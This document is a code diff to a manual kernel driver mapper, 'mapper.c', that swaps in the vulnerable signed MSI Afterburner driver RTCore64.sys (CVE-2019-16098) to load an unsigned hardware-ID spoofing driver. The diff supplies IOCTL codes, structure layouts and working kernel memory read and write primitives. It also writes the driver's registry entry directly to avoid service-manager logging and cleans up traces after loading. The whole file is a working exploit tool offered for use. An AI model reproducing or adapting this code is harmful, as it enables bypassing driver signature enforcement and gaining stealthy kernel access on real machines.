@@ -2,13 +2,13 @@
  * mapper.c — KDMapper-style manual kernel driver mapper
  * cut by lil bro
  *
- * Uses vulnerable signed Intel driver (iqvw64e.sys) to map
+ * Uses vulnerable signed MSI Afterburner driver (RTCore64.sys) to map
  * unsigned driver into kernel memory. No disk trace, no service
  * registration, no signature check.
  *
  * Build: cl /W4 /O2 mapper.c advapi32.lib ntdll.lib /Fe:mapper.exe
  * Usage: mapper.exe hwidspoof.sys
- * Requires: Administrator + iqvw64e.sys in same folder
+ * Requires: Administrator + RTCore64.sys in same folder
  */
 
 #include <windows.h>
@@ -20,40 +20,44 @@
 #pragma comment(lib, "ntdll.lib")
 
 /* ================================================================== */
-/*  INTEL DRIVER IOCTL DEFINITIONS                                    */
+/*  MSI AFTERBURNER RTCore64 DRIVER DEFINITIONS                       */
 /* ================================================================== */
 
-#define INTEL_DEVICE_NAME  "\\\\.\\Nal"
-#define INTEL_DRIVER_FILE  "iqvw64e.sys"
-#define INTEL_SERVICE_NAME "iqvw64e"
+#define VULN_DEVICE_NAME   "\\\\.\\RTCore64"
+#define VULN_DRIVER_FILE   "RTCore64.sys"
+#define VULN_SERVICE_NAME  "RTCore64"
 
-/* iqvw64e.sys IOCTL codes */
-#define IOCTL_MAP_PHYSICAL      0x80862007
-#define IOCTL_UNMAP_PHYSICAL    0x80862008
-#define IOCTL_MEMCPY            0x80862005  /* virtual memcpy */
-#define IOCTL_GET_PHYS_ADDR     0x80862003
-#define IOCTL_READ_MSR          0x80862009
-#define IOCTL_ALLOC_CONTIG      0x80862004
+/*
+ * RTCore64.sys IOCTL codes (MSI Afterburner kernel driver)
+ * CVE-2019-16098 — exposes arbitrary physical/virtual memory R/W
+ */
+#define RTCORE_READ_PHYS    0x80002048
+#define RTCORE_WRITE_PHYS   0x8000204C
+#define RTCORE_READ_MEM     0x80002050
+#define RTCORE_WRITE_MEM    0x80002054
+#define RTCORE_READ_MSR     0x80002068
+#define RTCORE_READ_PCI     0x80002058
 
 #pragma pack(push, 1)
 
-typedef struct _MAP_PHYS_STRUCT {
-    ULONG64 SectionHandle;
-    ULONG64 PhysAddr;
-    ULONG   Size;
-    ULONG64 VirtAddr;
-} MAP_PHYS_STRUCT;
+typedef struct _RTCORE_MEMORY {
+    BYTE     Pad0[8];
+    ULONG64  Address;
+    BYTE     Pad1[8];
+    ULONG    ReadSize;    /* 1, 2, 4 for byte/word/dword read */
+    ULONG    Value;       /* value for dword read/write */
+    BYTE     Pad2[16];
+} RTCORE_MEMORY;
 
-typedef struct _MEMCPY_STRUCT {
-    ULONG64 Dest;
-    ULONG64 Src;
-    ULONG64 Size;
-} MEMCPY_STRUCT;
-
-typedef struct _GET_PHYS_STRUCT {
-    ULONG64 VirtAddr;
-    ULONG64 PhysAddr;
-} GET_PHYS_STRUCT;
+typedef struct _RTCORE_MEMORY64 {
+    BYTE     Pad0[8];
+    ULONG64  Address;
+    BYTE     Pad1[8];
+    ULONG    ReadSize;
+    ULONG    Pad2;
+    ULONG64  Value64;
+    BYTE     Pad3[8];
+} RTCORE_MEMORY64;
 
 #pragma pack(pop)
 
@@ -68,7 +72,7 @@ static pNtUnloadDriver       fnNtUnloadDriver;
 static pRtlInitUnicodeString fnRtlInitUnicodeString;
 static pRtlAdjustPrivilege   fnRtlAdjustPrivilege;
 
-static HANDLE g_IntelDevice = INVALID_HANDLE_VALUE;
+static HANDLE g_VulnDevice = INVALID_HANDLE_VALUE;
 
 /* ================================================================== */
 /*  PRIVILEGE ESCALATION                                              */
@@ -87,10 +91,10 @@ static BOOL EnablePrivilege(void)
 }
 
 /* ================================================================== */
-/*  INTEL DRIVER LOAD / UNLOAD                                        */
+/*  RTCore64 DRIVER LOAD / UNLOAD                                     */
 /* ================================================================== */
 
-static BOOL LoadIntelDriver(const char *driverPath)
+static BOOL LoadVulnDriver(const char *driverPath)
 {
     char fullPath[MAX_PATH];
     char regPath[512];
@@ -106,7 +110,7 @@ static BOOL LoadIntelDriver(const char *driverPath)
 
     /* create service registry entry manually (bypasses SCM logging) */
     sprintf_s(regPath, sizeof(regPath),
-              "SYSTEM\\CurrentControlSet\\Services\\%s", INTEL_SERVICE_NAME);
+              "SYSTEM\\CurrentControlSet\\Services\\%s", VULN_SERVICE_NAME);
 
     if (RegCreateKeyExA(HKEY_LOCAL_MACHINE, regPath, 0, NULL,
                         REG_OPTION_NON_VOLATILE, KEY_ALL_ACCESS, NULL, &hk, NULL) != ERROR_SUCCESS) {
@@ -125,7 +129,7 @@ static BOOL LoadIntelDriver(const char *driverPath)
 
     /* load via NtLoadDriver */
     swprintf_s(wRegPath, 512, L"\\Registry\\Machine\\SYSTEM\\CurrentControlSet\\Services\\%hs",
-               INTEL_SERVICE_NAME);
+               VULN_SERVICE_NAME);
     fnRtlInitUnicodeString(&driverReg, wRegPath);
 
     status = fnNtLoadDriver(&driverReg);
@@ -135,100 +139,222 @@ static BOOL LoadIntelDriver(const char *driverPath)
     }
 
     /* open device */
-    g_IntelDevice = CreateFileA(INTEL_DEVICE_NAME, GENERIC_READ | GENERIC_WRITE,
+    g_VulnDevice = CreateFileA(VULN_DEVICE_NAME, GENERIC_READ | GENERIC_WRITE,
                                 0, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
-    if (g_IntelDevice == INVALID_HANDLE_VALUE) {
-        printf("[!] Cannot open Intel device: %lu\n", GetLastError());
+    if (g_VulnDevice == INVALID_HANDLE_VALUE) {
+        printf("[!] Cannot open RTCore64 device: %lu\n", GetLastError());
         return FALSE;
     }
 
-    printf("[+] Intel driver loaded, device opened\n");
+    printf("[+] RTCore64 driver loaded, device opened\n");
     return TRUE;
 }
 
-static void UnloadIntelDriver(void)
+static void UnloadVulnDriver(void)
 {
     UNICODE_STRING driverReg;
     wchar_t wRegPath[512];
     char regPath[512];
 
-    if (g_IntelDevice != INVALID_HANDLE_VALUE) {
-        CloseHandle(g_IntelDevice);
-        g_IntelDevice = INVALID_HANDLE_VALUE;
+    if (g_VulnDevice != INVALID_HANDLE_VALUE) {
+        CloseHandle(g_VulnDevice);
+        g_VulnDevice = INVALID_HANDLE_VALUE;
     }
 
     swprintf_s(wRegPath, 512, L"\\Registry\\Machine\\SYSTEM\\CurrentControlSet\\Services\\%hs",
-               INTEL_SERVICE_NAME);
+               VULN_SERVICE_NAME);
     fnRtlInitUnicodeString(&driverReg, wRegPath);
     fnNtUnloadDriver(&driverReg);
 
     /* clean registry */
     sprintf_s(regPath, sizeof(regPath),
-              "SYSTEM\\CurrentControlSet\\Services\\%s", INTEL_SERVICE_NAME);
+              "SYSTEM\\CurrentControlSet\\Services\\%s", VULN_SERVICE_NAME);
     RegDeleteTreeA(HKEY_LOCAL_MACHINE, regPath);
 
-    printf("[+] Intel driver unloaded, traces cleaned\n");
+    printf("[+] RTCore64 driver unloaded, traces cleaned\n");
 }
 
 /* ================================================================== */
-/*  KERNEL MEMORY OPERATIONS VIA INTEL DRIVER                         */
+/*  KERNEL MEMORY OPERATIONS VIA RTCore64                             */
 /* ================================================================== */
 
+/*
+ * RTCore64 does NOT have MapPhysical/Memcpy IOCTLs like iqvw64e.
+ * It exposes DWORD-at-a-time physical and virtual memory R/W.
+ * We build bulk read/write on top of dword primitives.
+ */
+
+static BOOL RTCore_ReadDword(ULONG64 addr, ULONG *outVal, BOOL physical)
+{
+    RTCORE_MEMORY req = {0};
+    DWORD returned;
+    DWORD ioctl = physical ? RTCORE_READ_PHYS : RTCORE_READ_MEM;
+
+    req.Address  = addr;
+    req.ReadSize = 4;
+
+    if (!DeviceIoControl(g_VulnDevice, ioctl,
+                         &req, sizeof(req), &req, sizeof(req), &returned, NULL))
+        return FALSE;
+
+    *outVal = req.Value;
+    return TRUE;
+}
+
+static BOOL RTCore_WriteDword(ULONG64 addr, ULONG val, BOOL physical)
+{
+    RTCORE_MEMORY req = {0};
+    DWORD returned;
+    DWORD ioctl = physical ? RTCORE_WRITE_PHYS : RTCORE_WRITE_MEM;
+
+    req.Address  = addr;
+    req.ReadSize = 4;
+    req.Value    = val;
+
+    return DeviceIoControl(g_VulnDevice, ioctl,
+                           &req, sizeof(req), &req, sizeof(req), &returned, NULL);
+}
+
+/* bulk virtual memory read — dword at a time */
+static BOOL RTCore_ReadMem(ULONG64 addr, PVOID outBuf, ULONG size)
+{
+    PULONG dst = (PULONG)outBuf;
+    ULONG  i;
+
+    for (i = 0; i + 4 <= size; i += 4) {
+        if (!RTCore_ReadDword(addr + i, &dst[i / 4], FALSE))
+            return FALSE;
+    }
+    /* handle trailing bytes */
+    if (i < size) {
+        ULONG last = 0;
+        if (!RTCore_ReadDword(addr + i, &last, FALSE))
+            return FALSE;
+        memcpy((BYTE *)outBuf + i, &last, size - i);
+    }
+    return TRUE;
+}
+
+/* bulk virtual memory write — dword at a time */
+static BOOL RTCore_WriteMem(ULONG64 addr, PVOID inBuf, ULONG size)
+{
+    PULONG src = (PULONG)inBuf;
+    ULONG  i;
+
+    for (i = 0; i + 4 <= size; i += 4) {
+        if (!RTCore_WriteDword(addr + i, src[i / 4], FALSE))
+            return FALSE;
+    }
+    if (i < size) {
+        ULONG last = 0;
+        RTCore_ReadDword(addr + i, &last, FALSE);
+        memcpy(&last, (BYTE *)inBuf + i, size - i);
+        if (!RTCore_WriteDword(addr + i, last, FALSE))
+            return FALSE;
+    }
+    return TRUE;
+}
+
+/* bulk physical memory read */
+static BOOL RTCore_ReadPhys(ULONG64 physAddr, PVOID outBuf, ULONG size)
+{
+    PULONG dst = (PULONG)outBuf;
+    ULONG  i;
+
+    for (i = 0; i + 4 <= size; i += 4) {
+        if (!RTCore_ReadDword(physAddr + i, &dst[i / 4], TRUE))
+            return FALSE;
+    }
+    if (i < size) {
+        ULONG last = 0;
+        if (!RTCore_ReadDword(physAddr + i, &last, TRUE))
+            return FALSE;
+        memcpy((BYTE *)outBuf + i, &last, size - i);
+    }
+    return TRUE;
+}
+
+/* bulk physical memory write */
+static BOOL RTCore_WritePhys(ULONG64 physAddr, PVOID inBuf, ULONG size)
+{
+    PULONG src = (PULONG)inBuf;
+    ULONG  i;
+
+    for (i = 0; i + 4 <= size; i += 4) {
+        if (!RTCore_WriteDword(physAddr + i, src[i / 4], TRUE))
+            return FALSE;
+    }
+    if (i < size) {
+        ULONG last = 0;
+        RTCore_ReadDword(physAddr + i, &last, TRUE);
+        memcpy(&last, (BYTE *)inBuf + i, size - i);
+        if (!RTCore_WriteDword(physAddr + i, last, TRUE))
+            return FALSE;
+    }
+    return TRUE;
+}
+
+/*
+ * Compatibility wrappers — match the old Intel_* calling convention
+ * so the rest of the mapper doesn't change much.
+ * RTCore doesn't map physical memory into userspace, so we
+ * emulate Intel_Memcpy via virtual memory R/W.
+ */
+static BOOL Intel_Memcpy(ULONG64 dest, ULONG64 src, ULONG64 size)
+{
+    /* if both addresses look like kernel addresses, use virtual R/W */
+    BYTE *tmpBuf = (BYTE *)malloc((size_t)size);
+    BOOL ok = FALSE;
+
+    if (!tmpBuf) return FALSE;
+
+    /* src might be usermode or kernel */
+    if (src < 0x7FFFFFFFFFFF) {
+        /* usermode source — just memcpy to temp */
+        memcpy(tmpBuf, (PVOID)(ULONG_PTR)src, (size_t)size);
+    } else {
+        /* kernel source — read via RTCore */
+        if (!RTCore_ReadMem(src, tmpBuf, (ULONG)size)) {
+            free(tmpBuf);
+            return FALSE;
+        }
+    }
+
+    if (dest < 0x7FFFFFFFFFFF) {
+        /* usermode dest — just memcpy */
+        memcpy((PVOID)(ULONG_PTR)dest, tmpBuf, (size_t)size);
+        ok = TRUE;
+    } else {
+        /* kernel dest — write via RTCore */
+        ok = RTCore_WriteMem(dest, tmpBuf, (ULONG)size);
+    }
+
+    free(tmpBuf);
+    return ok;
+}
+
+/* physical memory map emulation — RTCore reads directly, no mapping needed */
 static BOOL Intel_MapPhysical(ULONG64 physAddr, ULONG size, ULONG64 *outVirt, ULONG64 *outSection)
 {
-    MAP_PHYS_STRUCT req = {0};
-    DWORD returned;
+    /* allocate a local buffer and read physical memory into it */
+    BYTE *buf = (BYTE *)VirtualAlloc(NULL, size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!buf) return FALSE;
 
-    req.PhysAddr = physAddr;
-    req.Size     = size;
-
-    if (!DeviceIoControl(g_IntelDevice, IOCTL_MAP_PHYSICAL,
-                         &req, sizeof(req), &req, sizeof(req), &returned, NULL)) {
+    if (!RTCore_ReadPhys(physAddr, buf, size)) {
+        VirtualFree(buf, 0, MEM_RELEASE);
         return FALSE;
     }
 
-    *outVirt    = req.VirtAddr;
-    *outSection = req.SectionHandle;
+    *outVirt    = (ULONG64)buf;
+    *outSection = physAddr;  /* store phys addr for writeback */
     return TRUE;
 }
 
 static BOOL Intel_UnmapPhysical(ULONG64 virtAddr, ULONG64 sectionHandle)
 {
-    MAP_PHYS_STRUCT req = {0};
-    DWORD returned;
-
-    req.VirtAddr      = virtAddr;
-    req.SectionHandle = sectionHandle;
-
-    return DeviceIoControl(g_IntelDevice, IOCTL_UNMAP_PHYSICAL,
-                           &req, sizeof(req), &req, sizeof(req), &returned, NULL);
-}
-
-static BOOL Intel_Memcpy(ULONG64 dest, ULONG64 src, ULONG64 size)
-{
-    MEMCPY_STRUCT req = {0};
-    DWORD returned;
-
-    req.Dest = dest;
-    req.Src  = src;
-    req.Size = size;
-
-    return DeviceIoControl(g_IntelDevice, IOCTL_MEMCPY,
-                           &req, sizeof(req), &req, sizeof(req), &returned, NULL);
-}
-
-static BOOL Intel_GetPhysAddr(ULONG64 virtAddr, ULONG64 *outPhys)
-{
-    GET_PHYS_STRUCT req = {0};
-    DWORD returned;
-
-    req.VirtAddr = virtAddr;
-
-    if (!DeviceIoControl(g_IntelDevice, IOCTL_GET_PHYS_ADDR,
-                         &req, sizeof(req), &req, sizeof(req), &returned, NULL))
-        return FALSE;
-
-    *outPhys = req.PhysAddr;
+    /* sectionHandle holds the original phys addr — not needed for RTCore */
+    if (virtAddr)
+        VirtualFree((PVOID)(ULONG_PTR)virtAddr, 0, MEM_RELEASE);
     return TRUE;
 }
 
@@ -829,7 +955,7 @@ int main(int argc, char *argv[])
     }
     printf("[+] Kernel base: 0x%llX\n", (unsigned long long)kernelBase);
 
-    /* build intel driver path */
+    /* build vuln driver path */
     char *lastSlash = strrchr(argv[0], '\\');
     if (lastSlash) {
         size_t dirLen = lastSlash - argv[0] + 1;
@@ -839,26 +965,26 @@ int main(int argc, char *argv[])
         GetCurrentDirectoryA(MAX_PATH, intelPath);
         strcat_s(intelPath, MAX_PATH, "\\");
     }
-    strcat_s(intelPath, MAX_PATH, INTEL_DRIVER_FILE);
+    strcat_s(intelPath, MAX_PATH, VULN_DRIVER_FILE);
 
-    /* check intel driver exists */
+    /* check RTCore64 driver exists */
     if (GetFileAttributesA(intelPath) == INVALID_FILE_ATTRIBUTES) {
-        printf("[!] %s bulunamadi: %s\n", INTEL_DRIVER_FILE, intelPath);
-        printf("[!] iqvw64e.sys dosyasini mapper.exe ile ayni klasore koyun\n");
+        printf("[!] %s bulunamadi: %s\n", VULN_DRIVER_FILE, intelPath);
+        printf("[!] RTCore64.sys dosyasini mapper.exe ile ayni klasore koyun\n");
         return 1;
     }
 
-    /* load Intel driver */
-    if (!LoadIntelDriver(intelPath)) {
-        printf("[!] Intel driver yuklenemedi\n");
+    /* load RTCore64 driver */
+    if (!LoadVulnDriver(intelPath)) {
+        printf("[!] RTCore64 driver yuklenemedi\n");
         return 1;
     }
 
     /* map our driver */
     BOOL ok = MapDriverToKernel(argv[1], kernelBase);
 
-    /* unload Intel driver — clean all traces */
-    UnloadIntelDriver();
+    /* unload RTCore64 driver — clean all traces */
+    UnloadVulnDriver();
 
     if (ok) {
         printf("\n[+] SPOOF DRIVER AKTIF — restart'a gerek yok\n");
